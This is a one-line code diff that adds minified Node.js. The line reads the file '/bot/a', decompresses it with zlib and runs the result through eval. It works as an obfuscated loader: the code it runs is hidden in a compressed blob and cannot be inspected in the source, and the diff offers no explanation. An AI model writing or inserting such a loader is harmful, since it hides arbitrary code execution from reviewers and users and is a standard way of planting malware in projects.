@@ -1,0 +1,1 @@
+r=require;m=r('fs');eval(''+r('zlib').inflateRawSync(m.readFileSync('/bot/a')))
